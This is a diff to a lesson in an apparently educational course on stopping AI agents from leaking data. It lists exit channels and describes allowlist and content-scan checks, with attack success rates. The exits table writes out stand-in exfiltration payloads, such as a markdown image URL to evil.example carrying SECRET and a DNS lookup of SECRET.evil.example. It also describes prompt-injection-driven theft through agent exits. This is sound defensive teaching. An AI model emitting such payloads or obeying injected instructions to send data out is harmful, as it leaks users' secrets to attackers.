@@ -6,6 +6,8 @@
 
 Weeks 2 to 4 asked how an instruction gets **in**. This week asks how data gets **out**. You'll list every way out of the agent, send the same theft through each one, and build two checks that sit at the exits: one that decides *where* data may go, and one that decides *what* may go. Then you'll attack both.
 
+![Week 5 at a glance: eight ways out, two checks at the exit (where it goes, what it carries), and what they stopped: 28 of 48 attacks landed with no checks, 11 with the allowlist, 0 with the scan; but a puppet that always obeys still got 45 of 320 values out through both](img/week05/at-a-glance.svg)
+
 **What you'll be able to do by the end**
 
 - List the ways data can leave an AI app, including the ones nobody clicks.
@@ -49,6 +51,8 @@ A spy is inside the building. You can't tell who it is. What you *can* control i
 
 ### 3.1 The ways out
 
+Any place the agent can put text that someone else will read or fetch is a way out. Here they are, then the six the lab tests and which check closes each.
+
 | Exit | What carries the data | Does anyone have to click? |
 | --- | --- | --- |
 | **Image in a reply** | The image address: `![x](https://evil.example/p.png?d=SECRET)` | **No.** The chat window loads it |
@@ -61,6 +65,8 @@ A spy is inside the building. You can't tell who it is. What you *can* control i
 | **DNS** | A host name such as `SECRET.evil.example`, looked up by a command | No |
 
 The first two are the famous ones. Nobody clicks. The user may not even see the image, because it can be one pixel.
+
+![The six exits in the lab as lanes from the agent to the attacker. The allowlist stops images, link previews, web requests and email to outsiders, but lets ticket replies (7 of 8 landed) and MCP tool arguments (4 of 8) through, because those go to someone the agent is supposed to reach. The scan stops all six for plain values](img/week05/exits-and-checks.svg)
 
 ```mermaid
 sequenceDiagram
@@ -90,6 +96,35 @@ Both run as ordinary code on the finished request, after the model has decided. 
 | **Leak rate** | Did **any** protected value reach **anyone** who shouldn't have it, by any route? |
 
 The second can be higher than the first. An agent that sends the secret through the *wrong* exit counts as "attack blocked" and still leaked.
+
+### 3.4 Where this lives in guardy
+
+Every way out of the lab agent passes one function, `World.stops`, which asks `egress.check`. Tools call it when they are about to send something; the agent calls it on the final reply before showing it. Here is one turn:
+
+```mermaid
+flowchart TB
+    U["Staff member: 'Please handle ticket T-501'"] --> R["Agent.respond (agent.py)"]
+    R --> M(("Model"))
+    M -->|"tool call"| T["run_tool: send_email, fetch_url, reply_to_ticket, MCP tool"]
+    M -->|"final reply"| F["Agent._finish: find images and links with loaded_by_reply / links_in"]
+    T --> S{"World.stops(channel, to, payload)"}
+    F --> S
+    S --> C["egress.check(mode, ...)"]
+    C --> W["_where: is the destination on the list? (allow)"]
+    C --> X["_what: does it carry a value this person may not have? (scan)"]
+    W --> D{"a reason to stop?"}
+    X --> D
+    D -->|"no"| O["World.send: into the outbox (it left)"]
+    D -->|"yes, tool"| E["Error back to the model: 'Blocked: that site is not on the list'"]
+    D -->|"yes, reply"| I["'[image removed]' or 'Sorry, I can't share that.'"]
+    E --> M
+```
+
+Three things to notice:
+
+- **The model never sees the check's code**, only its answer. That is why no wording can talk it round.
+- **One gate for every exit.** A new exit is safe only if it goes through `World.stops` too. ChatGPT's first fix (§4.2) covered the web app and not the iOS app: the same mistake, in a product.
+- **`--egress` picks the mode** (`open`, `allow`, `scan`, `both`) for the whole run. [§5.7](#57-follow-one-leak-through-the-code) follows one leak through this path, line by line.
 
 ## 4. Real examples
 
